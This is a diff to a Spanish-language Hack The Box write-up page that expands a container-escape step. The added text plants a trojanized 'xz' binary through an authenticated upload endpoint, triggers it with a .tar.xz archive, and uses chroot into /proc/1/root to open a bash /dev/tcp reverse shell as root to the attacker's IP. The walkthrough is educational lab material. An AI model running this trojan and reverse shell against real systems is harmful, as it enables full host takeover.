@@ -150,7 +150,7 @@
     "keywords": ["CTF","HackTheBox"],
     
     "mainEntityOfPage": "true",
-    "wordCount": "1196"
+    "wordCount": "1398"
   }]
   </script>
 
@@ -650,7 +650,7 @@
   <div class="flex flex-row flex-wrap items-center">
     
     
-      <time datetime="2026-12-11T00:00:00&#43;00:00">11 de diciembre de 2026</time><span class="px-2 text-primary-500">&middot;</span><span>1196 palabras</span><span class="px-2 text-primary-500">&middot;</span><span title="Tiempo de lectura">6 mins</span><span class="px-2 text-primary-500">&middot;</span><span class="mb-[2px]">
+      <time datetime="2026-12-11T00:00:00&#43;00:00">11 de diciembre de 2026</time><span class="px-2 text-primary-500">&middot;</span><span>1398 palabras</span><span class="px-2 text-primary-500">&middot;</span><span title="Tiempo de lectura">7 mins</span><span class="px-2 text-primary-500">&middot;</span><span class="mb-[2px]">
   <span
     id="zen-mode-button"
     class="text-lg hover:text-primary-500"
@@ -1370,16 +1370,37 @@
     </span>        
     
 </h4>
-<p>Para tener shell interactiva en el host en lugar de depender de un fichero, cambiamos el troyano por este:</p>
-<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="o">(</span> /usr/sbin/chroot /proc/1/root /bin/bash -c <span class="se">\
-</span></span></span><span class="line"><span class="cl"><span class="se"></span>    <span class="s1">&#39;bash -i &gt;&amp; /dev/tcp/10.10.15.52/4444 0&gt;&amp;1&#39;</span> <span class="p">&amp;</span> <span class="o">)</span> &gt;/dev/null 2&gt;<span class="p">&amp;</span><span class="m">1</span>
-</span></span></code></pre></div><p>Desglosado:</p>
+<p>Leer la flag desde <code>/etc/hosts</code> funciona, pero no da shell interactiva en el host. Para eso se repite el ataque con un <code>xz</code> distinto, que en vez de copiar un fichero abre una conexión inversa hacia la máquina atacante. El resto del mecanismo es idéntico: se planta el binario, se empaqueta y se sube, y se dispara con un <code>.tar.xz</code>.</p>
+<p><strong>a) Escuchar en la máquina atacante</strong></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">nc -lvnp <span class="m">4444</span>
+</span></span></code></pre></div><p><strong>b) Crear el <code>xz</code> troyanizado</strong></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">cat &gt; xz <span class="s">&lt;&lt;&#39;EOF&#39;
+</span></span></span><span class="line"><span class="cl"><span class="s">#!/bin/sh
+</span></span></span><span class="line"><span class="cl"><span class="s">( /usr/sbin/chroot /proc/1/root /bin/bash -c \
+</span></span></span><span class="line"><span class="cl"><span class="s">    &#39;bash -i &gt;&amp; /dev/tcp/10.10.15.52/4444 0&gt;&amp;1&#39; &amp; ) &gt;/dev/null 2&gt;&amp;1
+</span></span></span><span class="line"><span class="cl"><span class="s">/bin/cat &gt; /dev/null
+</span></span></span><span class="line"><span class="cl"><span class="s">exit 0
+</span></span></span><span class="line"><span class="cl"><span class="s">EOF</span>
+</span></span><span class="line"><span class="cl">chmod <span class="m">755</span> xz
+</span></span><span class="line"><span class="cl">tar -cf trojan.tar xz
+</span></span><span class="line"><span class="cl">curl -s -u <span class="s1">&#39;bob:CorrectHorseBatteryStaple&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  -F <span class="s1">&#39;archive=@trojan.tar;type=application/x-tar&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  -F <span class="s1">&#39;workspace=/usr/bin&#39;</span> http://10.129.195.5/deploy
+</span></span></code></pre></div><p><strong>c) Disparar con un <code>.tar.xz</code></strong></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">tar -cJf trigger.tar.xz /etc/hostname
+</span></span><span class="line"><span class="cl">curl -s -u <span class="s1">&#39;bob:CorrectHorseBatteryStaple&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  -F <span class="s1">&#39;archive=@trigger.tar.xz;type=application/x-xz&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  -F <span class="s1">&#39;workspace=/tmp&#39;</span> http://10.129.195.5/deploy
+</span></span></code></pre></div><p>En la terminal del <code>nc</code> aparece una shell interactiva del host, ya como root.</p>
+<p><strong>Qué hace cada línea del troyano</strong></p>
 <ul>
-<li><code>/usr/sbin/chroot /proc/1/root /bin/bash -c ...</code> cambia la raíz al sistema de ficheros del host y ejecuta un <code>bash</code> suyo, no el del contenedor.</li>
-<li><code>bash -i &gt;&amp; /dev/tcp/10.10.15.52/4444 0&gt;&amp;1</code> abre una shell interactiva: <code>/dev/tcp</code> es una función de bash que abre el socket, <code>&gt;&amp;</code> manda stdout y stderr a él y <code>0&gt;&amp;1</code> redirige stdin al mismo canal.</li>
-<li><code>( ... &amp; )</code> lanza el conjunto en segundo plano dentro de una subshell, y <code>&gt;/dev/null 2&gt;&amp;1</code> silencia su salida. Así el <code>xz</code> troyano termina enseguida y no deja colgado el proceso de <code>dockerd</code>, que es quien espera su salida.</li>
+<li><code>( /usr/sbin/chroot /proc/1/root /bin/bash -c ... &amp; )</code>: <code>chroot</code> cambia la raíz al sistema de ficheros del host (a través de <code>/proc/1/root</code>) y ejecuta un <code>bash</code> suyo, no el del contenedor. Los paréntesis crean una subshell y <code>&amp;</code> lo lanza en segundo plano, para que el <code>xz</code> troyano no se quede esperando a la shell.</li>
+<li><code>bash -i &gt;&amp; /dev/tcp/10.10.15.52/4444 0&gt;&amp;1</code>: <code>bash -i</code> abre una shell interactiva; <code>/dev/tcp/&lt;ip&gt;/&lt;puerto&gt;</code> es una función propia de bash que abre el socket; <code>&gt;&amp;</code> redirige stdout y stderr a él, y <code>0&gt;&amp;1</code> manda stdin al mismo canal.</li>
+<li><code>&gt;/dev/null 2&gt;&amp;1</code>: silencia la salida de la subshell, para que no ensucie el stdout que <code>dockerd</code> está leyendo.</li>
+<li><code>/bin/cat &gt; /dev/null</code>: consume la entrada estándar. <code>dockerd</code> alimenta el binario con el tar a descomprimir, y si <code>xz</code> sale sin leerla el pipe se rompe con <code>SIGPIPE</code>.</li>
+<li><code>exit 0</code>: termina con éxito, para que <code>dockerd</code> no lo interprete como un fallo.</li>
 </ul>
-<p>Con la shell en el host leemos la flag de root.</p>
+<p>La dirección <code>10.10.15.52</code> es la IP de la interfaz <code>tun0</code> de la máquina atacante en la VPN de Hack The Box; cambia el puerto en el troyano y en el <code>nc</code> si quieres usar otro.</p>
 
 <h2 class="relative group">Resumen de la Intrusión 
     <div id="resumen-de-la-intrusión" class="anchor"></div>
